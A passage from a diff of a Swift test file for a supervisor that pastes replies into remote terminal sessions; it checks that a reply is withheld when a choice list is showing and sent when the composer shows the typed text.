+        #expect(await rig.supervisor.performReply(session, text: "rebase first") == .failed(
+            "The session on devbox is showing a list of choices, so the reply was not submitted, but some of it may have been typed there. Answer it in its terminal and check before sending again."))
+        #expect(await rig.helper.commands == ["capture", "paste", "capture"])
+
+        let composer = Rig(
+            replies: ["paste": #"{"sent":true}"#, "keys": #"{"sent":true}"#],
+            sequences: ["capture": [#"{"text":"> "}"#, #"{"text":"> 1. rebase first"}"#]])
+        composer.land(try Self.snapshot(pid: 4242, pane: Self.pane))
+        composer.store.upsert(session)
+        #expect(await composer.supervisor.performReply(session, text: "1. rebase first") == .sent)
     }
 
     @Test func noEnterWhenTheCountDoesNotRise() async throws {
@@ -1183,6 +1463,7 @@ struct RemoteAnswerTests {
         #expect(calls[3].arguments == [
             "pane": Self.paneValue, "keys": .array([.string("\n")]),
             "expect_more": .array([.object(["text": .string(probe), "before": .int(0)])]),
+            "expect": .array([.object(["no_selector": .object(["typed": .string(text)])])]),
             "pid": .int(4242), "comm": .string("kimi"),
         ])
         #expect(rig.supervisor.answering.isEmpty)
